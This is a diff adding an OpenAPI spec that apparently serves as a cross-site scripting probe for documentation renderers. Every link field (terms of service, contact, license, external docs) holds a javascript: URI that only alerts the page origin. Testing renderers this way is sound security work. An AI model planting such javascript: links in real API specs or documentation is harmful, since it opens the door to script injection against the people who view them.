@@ -1,0 +1,52 @@
+{
+  "openapi": "3.0.3",
+  "info": {
+    "title": "UFABC Next - link rendering probe",
+    "version": "1.0.0",
+    "description": "Benign probe for OpenAPI link fields. Any script execution displays only the current origin.",
+    "termsOfService": "javascript:alert('XSS-LINK-PROBE:'+location.origin)",
+    "contact": {
+      "name": "Contact probe",
+      "url": "javascript:alert('XSS-LINK-PROBE:'+location.origin)"
+    },
+    "license": {
+      "name": "License probe",
+      "url": "javascript:alert('XSS-LINK-PROBE:'+location.origin)"
+    }
+  },
+  "externalDocs": {
+    "description": "External documentation probe",
+    "url": "javascript:alert('XSS-LINK-PROBE:'+location.origin)"
+  },
+  "tags": [
+    {
+      "name": "probe",
+      "externalDocs": {
+        "description": "Tag documentation probe",
+        "url": "javascript:alert('XSS-LINK-PROBE:'+location.origin)"
+      }
+    }
+  ],
+  "servers": [
+    {
+      "url": "https://example.invalid"
+    }
+  ],
+  "paths": {
+    "/validation-only": {
+      "get": {
+        "tags": ["probe"],
+        "summary": "Display-only link probe",
+        "externalDocs": {
+          "description": "Operation documentation probe",
+          "url": "javascript:alert('XSS-LINK-PROBE:'+location.origin)"
+        },
+        "responses": {
+          "200": {
+            "description": "Display-only response"
+          }
+        }
+      }
+    }
+  }
+}
